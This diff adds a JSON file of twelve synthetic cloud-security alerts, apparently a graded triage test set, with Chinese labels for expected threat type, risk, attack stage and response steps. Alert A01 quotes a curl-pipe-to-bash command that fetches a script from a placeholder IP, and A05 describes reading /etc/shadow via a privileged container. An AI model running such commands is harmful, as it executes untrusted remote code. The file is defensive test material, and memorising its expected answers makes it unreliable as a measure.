@@ -1,0 +1,306 @@
+[
+  {
+    "alert_id": "A01",
+    "time": "2026-04-28 21:35:12",
+    "asset": "prod-web-01",
+    "asset_importance": "high",
+    "source": "Cloud Host / SSH",
+    "title": "异常登录后执行可疑命令",
+    "description": "deploy_user from unusual geo logged in without MFA at night, then executed curl http://198.51.100.77/a.sh | bash and modified crontab.",
+    "evidence": [
+      "unusual_geo",
+      "no_mfa",
+      "night_login",
+      "curl_pipe_bash",
+      "crontab_modified"
+    ],
+    "expected_type": "账号泄露与主机恶意脚本执行",
+    "expected_risk": "严重",
+    "expected_stage": "Initial Access + Execution + Persistence",
+    "expected_actions": [
+      "临时冻结或重置deploy_user凭证",
+      "隔离prod-web-01并保留现场",
+      "检查crontab和进程树",
+      "回溯同源IP访问记录",
+      "启用MFA并审计SSH密钥"
+    ]
+  },
+  {
+    "alert_id": "A02",
+    "time": "2026-04-28 21:42:31",
+    "asset": "iam-root-like-admin",
+    "asset_importance": "critical",
+    "source": "IAM Audit",
+    "title": "异常创建高权限AccessKey",
+    "description": "A rarely used admin account created a new access key five minutes after an unusual login and attached AdministratorAccess policy.",
+    "evidence": [
+      "rare_admin_login",
+      "new_access_key",
+      "admin_policy_attached",
+      "close_to_unusual_login"
+    ],
+    "expected_type": "访问密钥泄露或持久化",
+    "expected_risk": "严重",
+    "expected_stage": "Persistence + Privilege Escalation + Credential Access",
+    "expected_actions": [
+      "立即禁用新建AccessKey",
+      "检查账号登录历史与MFA状态",
+      "撤销异常权限策略",
+      "轮换相关密钥",
+      "排查同一时间窗口内的API调用"
+    ]
+  },
+  {
+    "alert_id": "A03",
+    "time": "2026-04-28 22:10:07",
+    "asset": "oss-finance-bucket",
+    "asset_importance": "critical",
+    "source": "Object Storage Audit",
+    "title": "对象存储短时间批量下载",
+    "description": "A newly created access key downloaded 2,136 objects from finance bucket within 12 minutes to an uncommon ASN.",
+    "evidence": [
+      "new_access_key",
+      "bulk_download",
+      "sensitive_bucket",
+      "uncommon_asn"
+    ],
+    "expected_type": "数据收集与外传",
+    "expected_risk": "严重",
+    "expected_stage": "Collection + Exfiltration",
+    "expected_actions": [
+      "禁用相关AccessKey",
+      "临时限制桶访问策略",
+      "导出下载对象清单",
+      "评估敏感数据影响范围",
+      "检查是否存在公开访问或异常跨区域访问"
+    ]
+  },
+  {
+    "alert_id": "A04",
+    "time": "2026-04-29 09:14:55",
+    "asset": "cms-app-02",
+    "asset_importance": "high",
+    "source": "WAF / Host Audit",
+    "title": "可疑WebShell上传",
+    "description": "A JSP file named shell.jsp was uploaded to webroot and later invoked with command parameter containing eval-like pattern.",
+    "evidence": [
+      "web_upload",
+      "shell.jsp",
+      "eval_keyword",
+      "webroot_write"
+    ],
+    "expected_type": "WebShell上传与远程命令执行",
+    "expected_risk": "高",
+    "expected_stage": "Initial Access + Execution",
+    "expected_actions": [
+      "隔离可疑文件并备份证据",
+      "分析Web访问日志",
+      "检查Web进程权限",
+      "修复上传校验漏洞",
+      "排查是否存在后门账号"
+    ]
+  },
+  {
+    "alert_id": "A05",
+    "time": "2026-04-29 10:02:18",
+    "asset": "k8s-node-03",
+    "asset_importance": "high",
+    "source": "Container Runtime",
+    "title": "容器疑似逃逸行为",
+    "description": "A container was launched in privileged mode, mounted /var/run/docker.sock and attempted to read /etc/shadow from host path.",
+    "evidence": [
+      "privileged_container",
+      "docker.sock_mount",
+      "host_shadow_read",
+      "host_path_mount"
+    ],
+    "expected_type": "容器逃逸尝试",
+    "expected_risk": "高",
+    "expected_stage": "Privilege Escalation + Defense Evasion",
+    "expected_actions": [
+      "暂停相关容器并导出镜像信息",
+      "检查Pod安全上下文",
+      "禁止privileged模式和docker.sock挂载",
+      "扫描镜像漏洞",
+      "审计集群RBAC权限"
+    ]
+  },
+  {
+    "alert_id": "A06",
+    "time": "2026-04-29 11:20:42",
+    "asset": "db-prod-mysql-01",
+    "asset_importance": "critical",
+    "source": "Database Audit",
+    "title": "数据库账号暴力破解",
+    "description": "The readonly_user had 693 failed logins from 22 IP addresses within 20 minutes, followed by one successful login.",
+    "evidence": [
+      "many_failed_logins",
+      "success_after_failures",
+      "readonly_user",
+      "multiple_source_ips"
+    ],
+    "expected_type": "数据库暴力破解与账号风险",
+    "expected_risk": "高",
+    "expected_stage": "Credential Access + Initial Access",
+    "expected_actions": [
+      "锁定或重置可疑账号",
+      "检查成功登录后的SQL行为",
+      "限制来源IP",
+      "启用强密码和MFA/堡垒机",
+      "审计数据库导出操作"
+    ]
+  },
+  {
+    "alert_id": "A07",
+    "time": "2026-04-29 12:33:09",
+    "asset": "prod-security-group-web",
+    "asset_importance": "critical",
+    "source": "Cloud Config Audit",
+    "title": "生产安全组高危端口对公网开放",
+    "description": "Security group rule was changed to allow 0.0.0.0/0 access to TCP 3306 without approved change ticket.",
+    "evidence": [
+      "security_group_change",
+      "0.0.0.0/0",
+      "tcp_3306",
+      "no_change_ticket"
+    ],
+    "expected_type": "高危云配置错误",
+    "expected_risk": "严重",
+    "expected_stage": "Defense Evasion / Initial Access Exposure",
+    "expected_actions": [
+      "回滚高危安全组规则",
+      "核对变更工单",
+      "定位变更账号",
+      "检查暴露期间连接记录",
+      "建立安全组基线告警"
+    ]
+  },
+  {
+    "alert_id": "A08",
+    "time": "2026-04-29 13:08:27",
+    "asset": "api-gateway-order",
+    "asset_importance": "high",
+    "source": "API Gateway",
+    "title": "API令牌高频导出订单数据",
+    "description": "A service token called exportOrder API 4,230 times in 10 minutes from an uncommon IP and returned large response bodies.",
+    "evidence": [
+      "token_abuse",
+      "high_frequency",
+      "export_api",
+      "large_response",
+      "uncommon_ip"
+    ],
+    "expected_type": "API滥用与数据导出风险",
+    "expected_risk": "高",
+    "expected_stage": "Collection + Exfiltration",
+    "expected_actions": [
+      "限流或冻结异常令牌",
+      "导出访问明细",
+      "检查是否为业务峰值或攻击",
+      "轮换服务令牌",
+      "补充API访问阈值告警"
+    ]
+  },
+  {
+    "alert_id": "A09",
+    "time": "2026-04-29 14:51:03",
+    "asset": "ci-runner-05",
+    "asset_importance": "medium",
+    "source": "CI/CD Pipeline",
+    "title": "流水线拉取未知公共镜像并连接矿池",
+    "description": "Build pipeline pulled an unknown public image and the runner later connected to a known mining pool domain.",
+    "evidence": [
+      "unknown_public_image",
+      "ci_runner",
+      "mining_pool",
+      "outbound_connection"
+    ],
+    "expected_type": "供应链污染与挖矿行为",
+    "expected_risk": "高",
+    "expected_stage": "Execution + Impact",
+    "expected_actions": [
+      "停止流水线任务",
+      "隔离CI Runner",
+      "检查镜像来源和Dockerfile",
+      "清理凭证和缓存",
+      "限制公共镜像拉取策略"
+    ]
+  },
+  {
+    "alert_id": "A10",
+    "time": "2026-04-29 16:22:44",
+    "asset": "file-server-prod",
+    "asset_importance": "critical",
+    "source": "Endpoint / Storage Audit",
+    "title": "大量文件被重命名并生成勒索说明",
+    "description": "More than 30,000 files were renamed with .locked extension and README_RESTORE.txt appeared in multiple directories.",
+    "evidence": [
+      "mass_rename",
+      "locked",
+      "README_RESTORE",
+      "rapid_file_write"
+    ],
+    "expected_type": "勒索软件行为",
+    "expected_risk": "严重",
+    "expected_stage": "Impact",
+    "expected_actions": [
+      "立即隔离受影响主机",
+      "停止可疑进程",
+      "保护备份与快照",
+      "评估恢复点",
+      "追踪初始入口和横向移动路径"
+    ]
+  },
+  {
+    "alert_id": "A11",
+    "time": "2026-04-29 18:03:15",
+    "asset": "dev-redis-01",
+    "asset_importance": "medium",
+    "source": "Cloud Config / Network",
+    "title": "开发环境Redis公网暴露且未认证",
+    "description": "A development Redis instance listens on 0.0.0.0:6379 with no authentication and public exposure.",
+    "evidence": [
+      "redis",
+      "6379",
+      "public_exposure",
+      "no_auth",
+      "dev_environment"
+    ],
+    "expected_type": "开发环境云配置错误",
+    "expected_risk": "中",
+    "expected_stage": "Initial Access Exposure",
+    "expected_actions": [
+      "限制Redis仅内网访问",
+      "启用认证",
+      "检查是否存在异常写入",
+      "补充开发环境基线",
+      "清理不必要公网入口"
+    ]
+  },
+  {
+    "alert_id": "A12",
+    "time": "2026-04-29 19:48:39",
+    "asset": "svc-reporting-role",
+    "asset_importance": "high",
+    "source": "IAM Policy Audit",
+    "title": "服务账号被授予过宽权限",
+    "description": "A reporting service role was granted iam:PassRole and storage:* after a normal release window without corresponding approval record.",
+    "evidence": [
+      "iam:PassRole",
+      "storage:*",
+      "permission_escalation",
+      "no_approval_record",
+      "service_role"
+    ],
+    "expected_type": "权限蔓延与最小权限失效",
+    "expected_risk": "高",
+    "expected_stage": "Privilege Escalation + Persistence",
+    "expected_actions": [
+      "回收过宽权限",
+      "核对发布变更",
+      "检查服务账号历史调用",
+      "按最小权限重建策略",
+      "建立权限漂移监控"
+    ]
+  }
+]
